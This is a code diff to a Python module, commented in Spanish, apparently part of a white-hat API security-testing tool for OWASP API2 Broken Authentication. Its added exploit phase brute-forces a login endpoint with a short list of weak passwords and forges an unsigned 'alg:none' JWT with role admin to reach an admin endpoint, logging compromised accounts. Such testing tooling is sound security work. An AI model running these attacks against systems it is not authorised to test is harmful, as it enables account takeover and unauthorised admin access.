@@ -12,6 +12,15 @@ from base_module import VulnerabilityModule
 
 logger = logging.getLogger("api2")
 
+# Diccionario acotado para demostracion White Hat controlada (sin DoS)
+DICCIONARIO_CONTROLADO = [
+    ("admin", "123456"),
+    ("admin", "password"),
+    ("admin", "admin"),
+    ("usuario", "usuario123"),
+    ("admin", "admin123"),
+]
+
 
 def _split_target(target: str):
     """Normaliza el target ('http://127.0.0.1:5000' o '127.0.0.1:5000') a (host, puerto)."""
@@ -36,6 +45,9 @@ class BrokenAuthenticationModule(VulnerabilityModule):
     owasp_id = "API2:2023"
     owasp_name = "Broken Authentication"
 
+    # ------------------------------------------------------------------
+    # Helpers HTTP y formateo (reutilizados en las tres fases)
+    # ------------------------------------------------------------------
     def _request(self, method: str, path: str, body: dict | None = None, headers: dict | None = None):
         host, port = _split_target(self.target)
         conn = http.client.HTTPConnection(host, port, timeout=5)
@@ -53,7 +65,7 @@ class BrokenAuthenticationModule(VulnerabilityModule):
             conn.close()
 
     def _hallazgo(self, fase, cwe, tactica, tecnica, descripcion, evidencia):
-        """Arma un hallazgo con el esquema JSON acordado por el equipo."""
+        """Arma un hallazgo con el esquema acordado por el equipo."""
         return {
             "vuln": self.owasp_id,
             "fase": fase,
@@ -65,14 +77,15 @@ class BrokenAuthenticationModule(VulnerabilityModule):
             "evidencia": evidencia,
         }
 
+    # ------------------------------------------------------------------
+    # Fase 1: Reconocimiento - enumerar endpoints y esquema de tokens
+    # ------------------------------------------------------------------
     def recon(self) -> list:
         logger.info("[API2][recon] %s", self.target)
         hallazgos = []
 
-        # 1. Identificar endpoint de autenticacion y perfilar servidor/estructura
         status_login, headers_login, body_login = self._request("POST", "/api/login", body={})
         if status_login in (200, 400, 401):
-            server_banner = headers_login.get("Server", "desconocido")
             hallazgos.append(self._hallazgo(
                 "reconocimiento",
                 ["CWE-287", "CWE-204"],
@@ -83,12 +96,11 @@ class BrokenAuthenticationModule(VulnerabilityModule):
                     "endpoint": "/api/login",
                     "metodo": "POST",
                     "status_code": status_login,
-                    "server_header": server_banner,
+                    "server_header": headers_login.get("Server", "desconocido"),
                     "respuesta_estructura": body_login,
                 },
             ))
 
-        # 2. Identificar recurso protegido y esquema de autorizacion esperado
         status_admin, headers_admin, body_admin = self._request("GET", "/api/admin")
         if status_admin == 401:
             hallazgos.append(self._hallazgo(
@@ -109,11 +121,13 @@ class BrokenAuthenticationModule(VulnerabilityModule):
         print(f"[API2][recon] Hallazgos preliminares: {len(hallazgos)}")
         return hallazgos
 
+    # ------------------------------------------------------------------
+    # Fase 2: Escaneo - confirmar ausencia de rate limit y debilidad JWT
+    # ------------------------------------------------------------------
     def scan(self, recon_result: list) -> list:
         logger.info("[API2][scan] %s", self.target)
         hallazgos = list(recon_result)
 
-        # 1. Prueba de ausencia de rate limiting (10 intentos fallidos controlados)
         intentos_prueba = 10
         codigos_respuesta = []
         for i in range(intentos_prueba):
@@ -139,10 +153,8 @@ class BrokenAuthenticationModule(VulnerabilityModule):
                 },
             ))
 
-        # 2. Sondeo de validacion debil de firma JWT (algoritmo 'none')
         header_none = _b64url_encode(json.dumps({"alg": "none", "typ": "JWT"}).encode())
         payload_probe = _b64url_encode(json.dumps({"sub": "probe_scan", "role": "user"}).encode())
-        # Importante: conservar el punto final vacio para mantener las 3 secciones JWT
         token_probe = f"{header_none}.{payload_probe}."
 
         status_jwt, _, body_jwt = self._request(
@@ -167,3 +179,104 @@ class BrokenAuthenticationModule(VulnerabilityModule):
 
         print(f"[API2][scan] Hallazgos acumulados: {len(hallazgos)}")
         return hallazgos
+
+    # ------------------------------------------------------------------
+    # Fase 3: Explotacion controlada - fuerza bruta acotada y JWT alg:none
+    # ------------------------------------------------------------------
+    def exploit(self, scan_result: list) -> list:
+        logger.info("[API2][exploit] %s", self.target)
+        hallazgos = list(scan_result)
+
+        # 1. Fuerza bruta controlada contra /api/login
+        tabla_intentos = []
+        credenciales_validas = []
+        token_ejemplo_decodificado = None
+
+        for username, password in DICCIONARIO_CONTROLADO:
+            status, _, body = self._request(
+                "POST",
+                "/api/login",
+                body={"username": username, "password": password},
+            )
+            exito = status == 200
+            tabla_intentos.append({
+                "username": username,
+                "password_probada": password,
+                "status_code": status,
+                "autenticado": exito,
+            })
+            if exito:
+                credenciales_validas.append(f"{username}:{password}")
+                if token_ejemplo_decodificado is None:
+                    try:
+                        token_raw = json.loads(body).get("token", "")
+                        partes = token_raw.split(".")
+                        if len(partes) == 3:
+                            token_ejemplo_decodificado = {
+                                "header": json.loads(_b64url_decode(partes[0])),
+                                "payload": json.loads(_b64url_decode(partes[1])),
+                            }
+                    except (json.JSONDecodeError, ValueError):
+                        pass
+
+        if credenciales_validas:
+            hallazgos.append(self._hallazgo(
+                "explotacion",
+                ["CWE-307", "CWE-522", "CWE-798"],
+                "TA0006 Credential Access",
+                "T1110.001 Brute Force: Password Guessing",
+                "Fuerza bruta controlada exitosa sobre /api/login por falta de bloqueo de intentos y credenciales debiles.",
+                {
+                    "endpoint": "/api/login",
+                    "tabla_intentos": tabla_intentos,
+                    "cuentas_comprometidas": credenciales_validas,
+                    "estructura_jwt_legitimo": token_ejemplo_decodificado,
+                },
+            ))
+
+        # 2. Falsificacion de JWT con alg:none y escalada de privilegios a /api/admin
+        forged_header = {"alg": "none", "typ": "JWT"}
+        forged_payload = {"sub": "auditor_whitehat", "role": "admin"}
+        forged_token = (
+            f"{_b64url_encode(json.dumps(forged_header).encode())}."
+            f"{_b64url_encode(json.dumps(forged_payload).encode())}."
+        )
+
+        status_admin, _, body_admin = self._request(
+            "GET",
+            "/api/admin",
+            headers={"Authorization": f"Bearer {forged_token}"},
+        )
+        if status_admin == 200:
+            try:
+                datos_admin = json.loads(body_admin)
+            except json.JSONDecodeError:
+                datos_admin = {"raw": body_admin}
+
+            hallazgos.append(self._hallazgo(
+                "explotacion",
+                ["CWE-347", "CWE-287"],
+                "TA0006 Credential Access",
+                "T1606 Forge Web Credentials",
+                "Falsificacion de token JWT con 'alg: none' aceptada por /api/admin; acceso administrativo obtenido sin firma.",
+                {
+                    "endpoint": "/api/admin",
+                    "token_forjado": forged_token,
+                    "header_forjado": forged_header,
+                    "payload_forjado": forged_payload,
+                    "status_code": status_admin,
+                    "respuesta_recurso_protegido": datos_admin,
+                },
+            ))
+
+        print(f"[API2][exploit] Hallazgos finales: {len(hallazgos)}")
+        return hallazgos
+
+
+if __name__ == "__main__":
+    import sys
+    target = sys.argv[1] if len(sys.argv) > 1 else "http://127.0.0.1:5000"
+    modulo = BrokenAuthenticationModule(target=target, verbose=True)
+    resultado = modulo.run("all")
+    print("\n=== HALLAZGOS (JSON) ===")
+    print(json.dumps(resultado, indent=2, ensure_ascii=False))
